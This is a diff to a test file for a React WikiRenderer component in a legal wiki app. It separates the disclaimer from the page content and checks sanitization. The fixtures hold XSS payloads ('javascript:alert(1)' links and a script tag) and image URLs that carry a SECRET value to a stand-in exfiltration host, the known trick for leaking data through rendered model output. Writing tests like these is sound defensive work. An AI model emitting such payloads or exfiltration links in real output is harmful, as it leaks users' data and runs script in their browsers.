@@ -1,11 +1,13 @@
-import { DISCLAIMER, parseSections, WIKI_DISCLAIMER, withDisclaimer } from '@legaltl/shared';
+import { DISCLAIMER, parseSections, WIKI_DISCLAIMER } from '@legaltl/shared';
 import { renderToStaticMarkup } from 'react-dom/server';
 import { describe, expect, it } from 'vitest';
 import { WikiRenderer } from './WikiRenderer';
 
 /** Ids of the rendered H2 elements, in order. */
-function renderedH2Ids(markdown: string): string[] {
-  const html = renderToStaticMarkup(<WikiRenderer markdown={markdown} />);
+function renderedH2Ids(markdown: string, disclaimerMd: string | null = WIKI_DISCLAIMER): string[] {
+  const html = renderToStaticMarkup(
+    <WikiRenderer disclaimerMd={disclaimerMd} markdown={markdown} />,
+  );
   return [...html.matchAll(/<h2 id="([^"]*)"/g)].map((m) => m[1]!);
 }
 
@@ -31,18 +33,48 @@ const BODIES: Record<string, string> = {
 
 describe('WikiRenderer heading ids match parseSections anchors', () => {
   it.each(Object.entries(BODIES))('%s', (_name, body) => {
-    const markdown = withDisclaimer(WIKI_DISCLAIMER, body);
-    expect(renderedH2Ids(markdown)).toEqual(parseSections(body).map((s) => s.anchor));
+    expect(renderedH2Ids(body)).toEqual(parseSections(body).map((s) => s.anchor));
+  });
+
+  it('gives headings in an admin-edited disclaimer no ids, so they cannot clash', () => {
+    const body = '## Notice\n\nText.';
+    expect(renderedH2Ids(body, '## Notice\n\nNot legal advice.')).toEqual(['notice']);
   });
 });
 
 describe('WikiRenderer', () => {
   it('shows the disclaimer as a notice, separate from the content', () => {
     const html = renderToStaticMarkup(
-      <WikiRenderer markdown={withDisclaimer(DISCLAIMER, 'Body **text**.')} />,
+      <WikiRenderer disclaimerMd={DISCLAIMER} markdown="Body **text**." />,
     );
-    expect(html).toMatch(new RegExp(`<p role="note"[^>]*>${escape(DISCLAIMER)}</p>`));
+    expect(html).toMatch(
+      new RegExp(`<div role="note"[^>]*><p>${escape(DISCLAIMER)}</p></div><div[^>]*><p>Body`),
+    );
     expect(html).toContain('<strong>text</strong>');
+  });
+
+  it('renders the disclaimer as sanitized Markdown, with safe links only', () => {
+    const html = renderToStaticMarkup(
+      <WikiRenderer
+        disclaimerMd={
+          'Not **legal advice**. See [terms](https://example.org/terms) and [x](javascript:alert(1)).' +
+          '\n\n<script>alert(1)</script>'
+        }
+        markdown="Body."
+        newTabLinks
+      />,
+    );
+    expect(html).toContain('<strong>legal advice</strong>');
+    expect(html).toContain(
+      '<a href="https://example.org/terms" target="_blank" rel="noopener noreferrer">terms</a>',
+    );
+    expect(html).not.toContain('javascript:');
+    expect(html).not.toContain('<script');
+  });
+
+  it('shows no notice when there is no disclaimer', () => {
+    const html = renderToStaticMarkup(<WikiRenderer disclaimerMd={null} markdown="Body." />);
+    expect(html).not.toContain('role="note"');
   });
 });
 
@@ -54,6 +86,7 @@ describe('WikiRenderer images', () => {
   it('loads images only from this site (no third-party requests from model output)', () => {
     const html = renderToStaticMarkup(
       <WikiRenderer
+        disclaimerMd={null}
         markdown={[
           '![a](https://exfil.example/a.gif?d=SECRET)',
           '![b](//exfil.example/b.gif)',
@@ -74,7 +107,9 @@ describe('WikiRenderer images', () => {
   });
 
   it('still drops unsafe link protocols', () => {
-    const html = renderToStaticMarkup(<WikiRenderer markdown="[x](javascript:alert(1))" />);
+    const html = renderToStaticMarkup(
+      <WikiRenderer disclaimerMd={null} markdown="[x](javascript:alert(1))" />,
+    );
     expect(html).not.toContain('javascript:');
   });
 });
